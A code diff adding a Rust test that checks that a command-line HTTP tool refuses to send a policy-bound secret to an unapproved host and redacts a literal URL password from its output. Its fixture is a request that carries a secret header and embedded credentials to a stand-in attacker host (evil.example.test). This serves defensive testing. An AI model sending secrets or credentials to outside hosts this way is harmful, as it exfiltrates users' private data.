@@ -552,6 +552,35 @@ fn dry_run_skips_oauth_when_auth_adds_authorization_header() {
 }
 
 #[test]
+fn dry_run_refusal_redacts_literal_request_credentials() {
+    let dir = TestDir::new("dry-run-refusal-redaction");
+    let literal = "literal-url-password-555";
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\npolicy_api = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "api.http",
+        &format!(
+            "GET https://user:{literal}@evil.example.test/\nX-Secret: {{{{secret:policy_api}}}}\n"
+        ),
+    );
+    let out = dir.suzi(&["run", "api.http", "--dry-run", "--json"]);
+    assert_eq!(out.status.code(), Some(1));
+    let doc = json(&out);
+    assert!(
+        doc["results"][0]["error"]
+            .as_str()
+            .unwrap_or("")
+            .contains("refused GET"),
+        "{doc}"
+    );
+    let rendered =
+        String::from_utf8_lossy(&out.stdout).to_string() + &String::from_utf8_lossy(&out.stderr);
+    assert!(!rendered.contains(literal), "{rendered}");
+}
+
+#[test]
 fn browser_oauth_refuses_bound_secret_on_disallowed_authorize_host() {
     let dir = TestDir::new("browser-oauth-policy");
     dir.write(
